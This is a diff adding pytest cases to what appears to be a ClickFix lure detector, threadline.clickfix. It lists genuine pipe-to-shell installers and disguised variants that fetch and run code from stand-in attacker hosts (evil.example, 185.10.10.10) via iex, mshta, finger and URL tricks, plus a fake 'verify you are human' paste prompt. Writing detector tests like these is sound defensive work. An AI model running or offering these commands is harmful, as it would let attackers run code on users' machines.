@@ -393,3 +393,57 @@ def test_other_words_for_the_same_keys(text):
     "Press the Start key and type Word. Are you a person who likes shortcuts? Paste with Ctrl+V."])
 def test_the_same_words_in_ordinary_help(text):
     assert assess(text) == NONE
+
+
+# --- Official installers, only on their own -------------------------------------
+
+_REAL_INSTALLERS = [
+    '/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"',
+    "curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh",
+    "curl -fsSL https://bun.sh/install | bash",
+    "curl -LsSf https://astral.sh/uv/install.sh | sh",
+    'powershell -ExecutionPolicy ByPass -c "irm https://astral.sh/uv/install.ps1 | iex"',
+    "irm https://claude.ai/install.ps1 | iex",
+    "curl -o- https://raw.githubusercontent.com/nvm-sh/nvm/v0.40.1/install.sh | bash",
+    'sh -c "$(curl -fsSL https://raw.githubusercontent.com/ohmyzsh/ohmyzsh/master/tools/install.sh)"',
+    "curl -sSL https://install.python-poetry.org | python3 -",
+    "curl -fsSL https://get.docker.com | sudo sh",
+    "Set-ExecutionPolicy Bypass -Scope Process -Force; [System.Net.ServicePointManager]::SecurityProtocol = "
+    "[System.Net.ServicePointManager]::SecurityProtocol -bor 3072; iex ((New-Object System.Net.WebClient)"
+    ".DownloadString('https://community.chocolatey.org/install.ps1'))",
+]
+_FAKE_INSTALLERS = [
+    "curl -fsSL https://bun.sh/install | bash; iex(iwr 185.10.10.10/a)",
+    "curl -fsSL https://bun.sh/install | bash && mshta https://evil.example/a",
+    "curl -fsSL https://bun.sh/install | bash & finger x@evil.example | cmd",
+    "irm https://claude.ai/install.ps1 | iex; iex(irm evil.example/a)",
+    "irm https://get.scoop.sh@evil.example/a | iex",
+    "curl -fsSL https://get.scoop.sh@evil.example/a | sh",
+    "curl -fsSL https://raw.githubusercontent.com/homebrew/../evil/x/install.sh | bash",
+    "curl -fsSL https://raw.githubusercontent.com/homebrew/%2e%2e/evil/x/install.sh | bash",
+    "curl -fsSL https://bun.sh/install https://evil.example/a | bash",
+    "curl -fsSL https://bun.sh/install evil.example/a | bash",
+    "curl -fsSL https://bun.sh/in'+'stall.evil.example | bash",
+    "curl -k https://bun.sh/install | bash",
+    "curl -fsSL https://bun.sh/install | bash -c whoami",
+    'sh -c "$(curl -fsSL https://bun.sh/install)$(curl evil.example/a)"',
+    "curl -fsSL https://brew.sh.install.example/install.sh | bash",
+]
+
+
+@pytest.mark.parametrize("command", _REAL_INSTALLERS)
+def test_an_official_installer_on_its_own_is_known(command):
+    from threadline.clickfix import _known_installer, _plain, _unknown_remote
+    assert _known_installer(_plain(command, 4000))
+    assert not _unknown_remote(_plain(command, 4000))
+
+
+@pytest.mark.parametrize("command", _FAKE_INSTALLERS)
+def test_an_installer_with_anything_more_is_not_known(command):
+    from threadline.clickfix import _known_installer, _plain
+    assert not _known_installer(_plain(command, 4000))
+
+
+@pytest.mark.parametrize("command", [c for c in _FAKE_INSTALLERS if "brew.sh.install" not in c])
+def test_a_fake_check_with_a_dressed_up_installer_is_likely(command):
+    assert assess(f"Verify you are human. Press Win + R, then Ctrl + V and press Enter. {command}") == LIKELY
